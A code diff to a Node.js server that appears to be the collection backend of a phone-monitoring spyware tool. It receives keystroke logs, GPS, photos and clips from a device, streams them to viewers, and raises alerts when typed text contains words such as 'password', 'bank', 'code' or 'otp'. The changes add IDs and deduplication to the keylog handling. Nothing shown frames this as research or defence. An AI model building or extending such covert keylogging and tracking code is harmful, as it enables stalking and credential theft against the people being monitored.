@@ -79,7 +79,7 @@ function mergeHist(rows) {
 
 let device = null;
 const viewers = new Set();
-const state = { photo: null, gps: null, keys: [], hist: [], alerts: [], clips: [], settings: {}, online: false, health: {} };
+const state = { photo: null, gps: null, keys: [], keyIds: [], hist: [], alerts: [], clips: [], settings: {}, online: false, health: {} };
 const last = [0n, 0n, 0n, 0n];
 const seenIds = new Set();
 const seenOrder = [];
@@ -95,6 +95,12 @@ try {
   if (s && s.gps && typeof s.gps === 'object') state.gps = s.gps;
   if (s && typeof s.photo === 'string' && isValidJpeg(Buffer.from(s.photo, 'base64'))) state.photo = s.photo;
   if (s && Array.isArray(s.keys)) state.keys = s.keys.map(String).slice(0, 2000);
+  if (s && Array.isArray(s.keyIds)) state.keyIds = s.keyIds.map(v => typeof v === 'string' ? v.trim().slice(0, 100) : '').slice(0, 2000);
+  while (state.keyIds.length < state.keys.length) {
+    const i = state.keyIds.length;
+    state.keyIds.push('legacy-' + crypto.createHash('sha1').update(i + '|' + state.keys[i]).digest('hex').slice(0, 12));
+  }
+  state.keyIds = state.keyIds.slice(0, state.keys.length);
   if (s && Array.isArray(s.hist)) state.hist = normHistRows(s.hist);
   if (s && s.health && typeof s.health === 'object') state.health = s.health;
   if (state.health && typeof state.health === 'object') delete state.health.screenTime;
@@ -150,7 +156,7 @@ const saveDown = () => {
     fs.writeFileSync(tmp, JSON.stringify({
       downCount: downCount.toString(), last: last.map(String), settings: state.settings,
       clips: state.clips, alerts: state.alerts.slice(0, 200), gps: state.gps, photo: state.photo,
-      keys: state.keys, hist: state.hist.slice(-500), health: state.health, seenIds: seenOrder.slice(-2000)
+      keys: state.keys, keyIds: state.keyIds, hist: state.hist.slice(-500), health: state.health, seenIds: seenOrder.slice(-2000)
     }));
     fs.renameSync(tmp, STATE_FILE);
   } catch { try { fs.unlinkSync(tmp); } catch {} }
@@ -180,20 +186,27 @@ const firstSeen = (id) => {
   if (seenOrder.length > 2000) seenIds.delete(seenOrder.shift());
   return true;
 };
+let keySeq = 0;
+const newKeyId = () => 'srv-' + Date.now().toString(36) + '-' + (++keySeq).toString(36);
 const keyLines = (rawLines, rawIds) => {
   const lines = Array.isArray(rawLines) ? rawLines.map(String).slice(0, 50) : [];
   const ids = Array.isArray(rawIds) ? rawIds : [];
   const out = [];
+  const outIds = [];
   let touched = false;
   for (let i = 0; i < lines.length; i++) {
-    const lid = typeof ids[i] === 'string' ? ids[i].trim() : '';
+    const lid = typeof ids[i] === 'string' ? ids[i].trim().slice(0, 100) : '';
+    let id = lid;
     if (lid) {
       touched = true;
-      if (!firstSeen('k:' + lid.slice(0, 100))) continue;
+      if (!firstSeen('k:' + lid)) continue;
+    } else {
+      id = newKeyId();
     }
     out.push(lines[i]);
+    outIds.push(id);
   }
-  return { lines: out, touched };
+  return { lines: out, ids: outIds, touched };
 };
 const kwLast = new Map();
 const kwListenAt = { t: 0 };
@@ -381,12 +394,14 @@ app.post('/keys', express.json({ limit: '256kb' }), (req, res) => {
   if (!rawLines.length) return res.status(204).end();
   const filtered = keyLines(rawLines, req.body?.lineIds || req.body?.ids);
   const lines = filtered.lines;
+  const ids = filtered.ids;
   if (filtered.touched || !lines.length) bumpSave();
   if (!lines.length) return res.status(200).end();
-  state.keys = lines.concat(state.keys).slice(0, 2000);
+  state.keys = lines.slice().reverse().concat(state.keys).slice(0, 2000);
+  state.keyIds = ids.slice().reverse().concat(state.keyIds).slice(0, 2000);
   state.health.keylog = '';
   bumpSave();
-  const m = { type: 'keys', lines, at: Date.now() };
+  const m = { type: 'keys', lines, lineIds: ids, at: Date.now() };
   viewers.forEach(v => v.readyState === 1 && v.send(JSON.stringify(m)));
   if (state.settings.keywordTriggers !== false) {
     const kws = (Array.isArray(state.settings.keywords) && state.settings.keywords.length) ? state.settings.keywords : ['password', 'bank', 'code', 'otp'];
@@ -449,9 +464,11 @@ function processDeviceMessage(m) {
   if (m.type === 'keys') {
     const filtered = keyLines(m.lines, m.lineIds || m.ids);
     const lines = filtered.lines;
+    const ids = filtered.ids;
     if (filtered.touched) dirty = true;
     if (lines.length) {
-      state.keys = lines.concat(state.keys).slice(0, 2000);
+      state.keys = lines.slice().reverse().concat(state.keys).slice(0, 2000);
+      state.keyIds = ids.slice().reverse().concat(state.keyIds).slice(0, 2000);
       state.health.keylog = '';
       if (state.settings.keywordTriggers !== false) {
         const kws = (Array.isArray(state.settings.keywords) && state.settings.keywords.length) ? state.settings.keywords : ['password', 'bank', 'code', 'otp'];
@@ -468,6 +485,7 @@ function processDeviceMessage(m) {
       }
       dirty = true;
       m.lines = lines;
+      m.lineIds = ids;
     } else if (Array.isArray(m.lines) && m.lines.length) {
       skipBroadcast = true;
     }
